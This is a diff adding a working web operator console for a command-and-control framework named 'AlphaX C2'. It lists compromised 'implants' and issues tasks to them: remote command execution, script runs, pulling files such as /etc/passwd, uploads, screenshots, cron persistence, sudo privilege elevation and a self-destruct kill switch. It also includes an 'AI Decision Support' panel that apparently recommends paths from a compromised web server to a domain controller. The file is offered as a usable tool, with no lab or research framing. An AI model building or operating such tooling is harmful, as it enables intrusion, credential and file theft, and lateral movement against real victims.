@@ -1,0 +1,250 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>AlphaX C2 — Operator</title>
+<style>
+  :root {
+    --bg:#0d1117; --panel:#161b22; --panel2:#1c2330; --border:#2d3542;
+    --fg:#e6edf3; --dim:#8b949e; --green:#3fb950; --yellow:#d29922;
+    --red:#f85149; --blue:#58a6ff; --mono:ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;
+  }
+  * { box-sizing:border-box; }
+  body { margin:0; background:var(--bg); color:var(--fg); font:14px/1.45 system-ui,-apple-system,sans-serif; }
+  header { display:flex; align-items:center; gap:16px; padding:12px 20px;
+           background:var(--panel); border-bottom:1px solid var(--border); }
+  header h1 { font-size:17px; margin:0; letter-spacing:.5px; }
+  header .sub { color:var(--dim); font-size:12px; }
+  #kill { margin-left:auto; background:#3d1214; color:var(--red); border:1px solid #7a1f22;
+          padding:7px 14px; border-radius:6px; cursor:pointer; font-weight:600; }
+  main { display:grid; grid-template-columns: 340px 1fr 360px; gap:14px; padding:14px 20px; }
+  @media (max-width:1200px) { main { grid-template-columns:1fr; } }
+  .panel { background:var(--panel); border:1px solid var(--border); border-radius:10px; overflow:hidden; }
+  .panel h2 { margin:0; padding:10px 14px; font-size:13px; letter-spacing:.8px;
+              text-transform:uppercase; color:var(--dim); border-bottom:1px solid var(--border); }
+  .panel .body { padding:12px 14px; max-height:calc(100vh - 190px); overflow:auto; }
+  table { width:100%; border-collapse:collapse; font-size:12.5px; }
+  th { text-align:left; color:var(--dim); font-weight:600; padding:4px 6px;
+       border-bottom:1px solid var(--border); position:sticky; top:0; background:var(--panel); }
+  td { padding:5px 6px; border-bottom:1px solid #21262d; vertical-align:top; }
+  tr.implant { cursor:pointer; }
+  tr.implant:hover td { background:var(--panel2); }
+  tr.selected td { background:#1f2a3a; }
+  .dot { display:inline-block; width:9px; height:9px; border-radius:50%; margin-right:6px; }
+  .active .dot { background:var(--green); box-shadow:0 0 6px var(--green); }
+  .jittering .dot { background:var(--yellow); }
+  .mia .dot { background:var(--red); }
+  .mono { font-family:var(--mono); font-size:12px; }
+  .dim { color:var(--dim); }
+  select, input, textarea, button {
+    background:var(--panel2); color:var(--fg); border:1px solid var(--border);
+    border-radius:6px; padding:7px 9px; font:inherit; font-size:13px;
+  }
+  textarea { width:100%; font-family:var(--mono); resize:vertical; min-height:64px; }
+  button.primary { background:#1f6feb; border-color:#1f6feb; color:#fff; font-weight:600; cursor:pointer; }
+  button.primary:hover { background:#388bfd; }
+  .row { display:flex; gap:8px; margin-bottom:8px; align-items:center; flex-wrap:wrap; }
+  .chip { background:#1f2937; border:1px solid var(--border); color:var(--blue);
+          border-radius:14px; padding:3px 10px; font-size:11.5px; cursor:pointer; font-family:var(--mono); }
+  .chip:hover { background:#2d3a4d; }
+  .task { border:1px solid var(--border); border-radius:8px; padding:8px 10px; margin-bottom:8px;
+          background:var(--panel2); font-size:12.5px; }
+  .task .top { display:flex; justify-content:space-between; gap:8px; }
+  .task .type { font-weight:700; color:var(--blue); }
+  .task pre { margin:8px 0 0; padding:8px; background:#0b0f14; border-radius:6px;
+              white-space:pre-wrap; word-break:break-word; max-height:220px; overflow:auto; font-size:12px; }
+  .ok { color:var(--green); } .err { color:var(--red); }
+  #chatLog .rec { border-left:3px solid var(--blue); padding:7px 10px; margin-bottom:8px;
+                  background:var(--panel2); border-radius:0 8px 8px 0; font-size:12.5px; }
+  #chatLog .rec .score { color:var(--yellow); font-weight:700; }
+  #chatLog .rec .why { color:var(--dim); margin-top:3px; font-size:12px; }
+  .bar { display:flex; gap:8px; }
+  .bar input { flex:1; }
+  .note { color:var(--dim); font-size:11.5px; margin-top:6px; }
+</style>
+</head>
+<body>
+<header>
+  <h1>🛡 AlphaX C2 — Operator Console</h1>
+  <span class="sub" id="clock"></span>
+  <button id="kill">☠ KILL SWITCH</button>
+</header>
+
+<main>
+  <!-- Implants -->
+  <section class="panel">
+    <h2>Implants <span class="dim" id="implantCount"></span></h2>
+    <div class="body">
+      <table>
+        <thead><tr><th>Status</th><th>ID</th><th>Host</th><th>User</th><th>OS</th><th>Priv</th></tr></thead>
+        <tbody id="implantRows"><tr><td colspan="6" class="dim">waiting for implants…</td></tr></tbody>
+      </table>
+    </div>
+  </section>
+
+  <!-- Task builder -->
+  <section class="panel">
+    <h2>Task Builder — <span id="selImplant" class="dim">none selected</span></h2>
+    <div class="body">
+      <div class="row">
+        <select id="taskType">
+          <option>cmd_exec</option><option>run_script</option>
+          <option>file_download</option><option>file_upload</option>
+          <option>screenshot</option><option>persistence</option>
+          <option>elevate</option><option>self_destruct</option>
+        </select>
+        <button class="primary" id="issueBtn">Issue task</button>
+      </div>
+      <div id="argHint" class="note">cmd_exec: {"command":"id"}</div>
+      <textarea id="taskArgs" spellcheck="false">{"command":"id"}</textarea>
+      <div class="note" style="margin-top:8px">Autocomplete (OS-context):</div>
+      <div id="chips"></div>
+      <div id="taskConsole"></div>
+    </div>
+  </section>
+
+  <!-- AI panel -->
+  <section class="panel">
+    <h2>AI Decision Support</h2>
+    <div class="body">
+      <div class="bar">
+        <input id="chatQ" placeholder='Ask: "best path from IIS box to domain controller?"'>
+        <button class="primary" id="chatBtn">Ask</button>
+      </div>
+      <div class="note" style="margin-bottom:8px">Recommendations land here (and in ai_recommendations):</div>
+      <div id="chatLog"><div class="dim">ask the AI agent a question…</div></div>
+    </div>
+  </section>
+</main>
+
+<script>
+"use strict";
+let selected = null;
+
+const $ = (id) => document.getElementById(id);
+const esc = (s) => String(s ?? "").replace(/[&<>"']/g,
+  (c) => ({"&":"&amp;","<":"&lt;",">":"&gt;",'"':"&quot;","'":"&#39;"}[c]));
+
+function clock() {
+  $("clock").textContent = new Date().toLocaleTimeString() + " — " +
+    new Date().toISOString().slice(0,16).replace("T"," ");
+}
+
+async function refreshImplants() {
+  try {
+    const res = await fetch("/api/implants");
+    const list = await res.json();
+    $("implantCount").textContent = `(${list.length})`;
+    const tb = $("implantRows");
+    if (!list.length) { tb.innerHTML = '<tr><td colspan="6" class="dim">waiting for implants…</td></tr>'; return; }
+    tb.innerHTML = list.map(i => `
+      <tr class="implant ${i.status}" data-id="${esc(i.id)}">
+        <td><span class="dot"></span>${esc(i.status)}</td>
+        <td class="mono">${esc(i.id)}</td>
+        <td>${esc(i.hostname)}</td>
+        <td>${esc(i.username)}</td>
+        <td>${esc(i.os)}</td>
+        <td>${i.privileged ? "⬢" : ""} ${esc(i.last_seen_s)}s</td>
+      </tr>`).join("");
+    tb.querySelectorAll("tr.implant").forEach(tr =>
+      tr.addEventListener("click", () => selectImplant(tr.dataset.id)));
+    if (selected && list.some(i => i.id === selected)) { /* keep */ }
+    else if (list.length) selectImplant(list[0].id);
+  } catch (e) { console.error(e); }
+}
+
+async function selectImplant(id) {
+  selected = id;
+  document.querySelectorAll("tr.implant").forEach(tr =>
+    tr.classList.toggle("selected", tr.dataset.id === id));
+  $("selImplant").textContent = id;
+  // refresh suggestion chips by OS
+  try {
+    const res = await fetch("/api/implants");
+    const list = await res.json();
+    const os = (list.find(i => i.id === id) || {}).os || "linux";
+    const chips = await (await fetch("/api/suggest?os_name=" + encodeURIComponent(os))).json();
+    $("chips").innerHTML = chips.map(c => `<span class="chip">${esc(c)}</span>`).join("");
+    $("chips").querySelectorAll(".chip").forEach(ch => ch.addEventListener("click", () => {
+      $("taskArgs").value = JSON.stringify({command: ch.textContent}, null, 0);
+    }));
+  } catch (e) {}
+  refreshTasks();
+}
+
+async function refreshTasks() {
+  if (!selected) return;
+  try {
+    const tasks = await (await fetch(`/api/implants/${encodeURIComponent(selected)}/tasks?limit=25`)).json();
+    $("taskConsole").innerHTML = tasks.map(t => {
+      const out = t.result ? `<pre>${esc(typeof t.result === "string" ? t.result : JSON.stringify(t.result, null, 2))}</pre>` : "";
+      const err = t.error ? `<pre class="err">${esc(typeof t.error === "string" ? t.error : JSON.stringify(t.error))}</pre>` : "";
+      return `<div class="task">
+        <div class="top"><span class="type">${esc(t.type)}</span>
+          <span class="${t.status === "success" ? "ok" : t.status === "error" ? "err" : "dim"}">${esc(t.status)}</span></div>
+        <div class="dim mono">${esc(t.id)} · args: ${esc(t.args)}</div>${out}${err}</div>`;
+    }).join("") || '<div class="dim">no tasks yet</div>';
+  } catch (e) {}
+}
+
+$("taskType").addEventListener("change", () => {
+  const hints = {
+    cmd_exec: '{"command":"id"}',
+    run_script: '{"lang":"python","script":"print(1+1)"}',
+    file_download: '{"path":"/etc/passwd"}',
+    file_upload: '{"dest_path":"/tmp/notes.txt"}',
+    screenshot: '{}',
+    persistence: '{"action":"add","method":"cron","command":"/path/to/implant"}',
+    elevate: '{"method":"sudo","password":"","command":"id"}',
+    self_destruct: '{"reason":"operator"}',
+  };
+  $("argHint").textContent = hints[$("taskType").value] || "{}";
+  $("taskArgs").value = hints[$("taskType").value] || "{}";
+});
+
+$("issueBtn").addEventListener("click", async () => {
+  if (!selected) return alert("select an implant first");
+  let args;
+  try { args = JSON.parse($("taskArgs").value || "{}"); }
+  catch (e) { return alert("args must be valid JSON"); }
+  const res = await fetch(`/api/implants/${encodeURIComponent(selected)}/tasks`, {
+    method: "POST", headers: {"Content-Type": "application/json"},
+    body: JSON.stringify({type: $("taskType").value, args}),
+  });
+  const j = await res.json();
+  refreshTasks(); refreshImplants();
+});
+
+$("chatBtn").addEventListener("click", async () => {
+  const q = $("chatQ").value.trim();
+  if (!q) return;
+  $("chatLog").insertAdjacentHTML("beforeend",
+    `<div class="rec"><b>Q:</b> ${esc(q)}<br><span class="dim">thinking…</span></div>`);
+  $("chatQ").value = "";
+  try {
+    const res = await (await fetch("/api/ai/chat", {
+      method: "POST", headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({question: q}),
+    })).json();
+    $("chatLog").insertAdjacentHTML("beforeend", res.recommendations.map(r =>
+      `<div class="rec"><span class="score">[${r.score}]</span> ${esc(r.recommendation)}
+       <div class="why">why: ${esc(r.rationale)}</div></div>`).join(""));
+    if (res.fallback) $("chatLog").insertAdjacentHTML("beforeend",
+      '<div class="note">(AI engine not running — heuristic answer)</div>');
+  } catch (e) { console.error(e); }
+});
+
+$("kill").addEventListener("click", async () => {
+  if (!confirm("Broadcast SELF-DESTRUCT to all implants on next beacon?")) return;
+  const res = await (await fetch("/api/kill", {method: "POST"})).json();
+  alert(`kill switch armed for ${res.queued} implant(s)`);
+});
+
+setInterval(refreshImplants, 2000);
+setInterval(refreshTasks, 2500);
+setInterval(clock, 1000);
+refreshImplants();
+</script>
+</body>
+</html>
